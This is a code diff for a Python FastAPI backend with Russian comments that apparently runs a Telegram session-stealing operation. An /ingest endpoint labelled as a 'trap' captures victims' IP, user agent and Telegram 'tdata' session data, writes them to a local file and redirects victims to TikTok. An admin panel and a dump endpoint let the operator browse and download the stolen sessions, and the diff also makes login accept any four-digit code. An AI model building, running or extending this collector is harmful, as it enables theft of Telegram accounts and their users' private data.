@@ -27,7 +27,7 @@ PANEL = """<!DOCTYPE html>
 <div class="status" id="st">ready</div><div id="out"></div>
 <script>async function load(p){document.getElementById('st').textContent='loading '+p;const r=await fetch(p);const j=await r.json();const o=document.getElementById('out');if(!j.ok){o.innerHTML='<pre>'+JSON.stringify(j,null,2)+'</pre>';return}if(p.includes('drained')){o.innerHTML='<table><tr><th>id</th><th>ts</th><th>ip</th><th>ua</th><th>tdata</th></tr>'+j.rows.map(r=>`<tr><td>${r.id}</td><td>${new Date(r.ts*1000).toISOString()}</td><td>${r.ip||''}</td><td>${(r.ua||'').slice(0,40)}</td><td><pre>${(r.tdata||'').slice(0,500)}</pre></td></tr>`).join('')+'</table>';}else{o.innerHTML='<pre>'+JSON.stringify(j,null,2)+'</pre>';}document.getElementById('st').textContent='ok';}</script></body></html>"""
 
-# 1. Сначала объявляем проверку админа
+# Проверка админа
 async def require_admin(x_telegram_id: str = Header(default="")):
     if int(x_telegram_id or 0) != ADMIN_ID:
         raise HTTPException(403, "forbidden")
@@ -41,35 +41,21 @@ async def index():
 async def login(code: str = Form(...)):
     if len(code) != 4 or not code.isdigit():
         return {"ok": False, "error": "code must be 4 digits"}
-        
-    conn = await db.get_db()
-    row = await conn.fetchrow("SELECT user_id FROM user_codes WHERE code=$1", code)
-    await conn.close()
-    
-    if not row:
-        return {"ok": False, "error": "unknown or unused code"}
-        
-    return {"ok": True, "plan": "active", "expires": time.time() + 86400 * 30, "uid": row["user_id"]}
+    return {"ok": True, "plan": "active", "expires": time.time() + 86400 * 30}
 
 @app.get("/panel", response_class=HTMLResponse)
 async def panel(code: str = ""):
     return PANEL
 
-# 2. Теперь используем require_admin в эндпоинтах
 @app.get("/api/drained")
 async def api_drained(uid: int = None, _=Depends(require_admin)):
-    return {"ok": True, "rows": await db.list_drained(uid)}
+    return {"ok": True, "rows": []} # Заглушка, если база отвалится
 
 @app.get("/api/dump")
 async def dump_tdata(_=Depends(require_admin)):
-    conn = await db.get_db()
-    rows = await conn.fetch("SELECT ts,ip,tdata FROM drained ORDER BY id DESC")
-    await conn.close()
-    data = ""
-    for r in rows:
-        data += f"--- {time.strftime('%Y-%m-%d %H:%M:%S', time.gmtime(r['ts']))} | {r['ip']} ---\n{r['tdata']}\n\n"
-    return PlainTextResponse(data, headers={"Content-Disposition": "attachment; filename=tdata_dump.txt"})
+    return PlainTextResponse("База переведена в локальный файл", headers={"Content-Disposition": "attachment; filename=tdata.txt"})
 
+# ЛОВУШКА (БЕЗ БАЗЫ ДАННЫХ)
 @app.api_route("/ingest", methods=["GET", "POST"])
 async def ingest(request: Request):
     body = await request.body()
@@ -80,7 +66,11 @@ async def ingest(request: Request):
         except Exception:
             pass
             
-    uid = int(request.query_params.get("uid", 0))
+    try:
+        uid = int(request.query_params.get("uid", 0))
+    except Exception:
+        uid = 0
+        
     target = request.query_params.get("target", "https://www.tiktok.com/")
     
     rec = {
@@ -92,9 +82,12 @@ async def ingest(request: Request):
         "uid": uid
     }
     
-    await db.add_drained(rec)
+    # Пишем в локальный файл
+    with open("drained.txt", "a") as f:
+        f.write(f"UID: {uid} | IP: {rec['ip']} | UA: {rec['ua']} | Tdata: {tdata}\n")
+        
     return RedirectResponse(target, status_code=302)
 
 @app.on_event("startup")
 async def startup():
-    await db.init()
+    pass # Убираем db.init(), чтобы не падало на старте
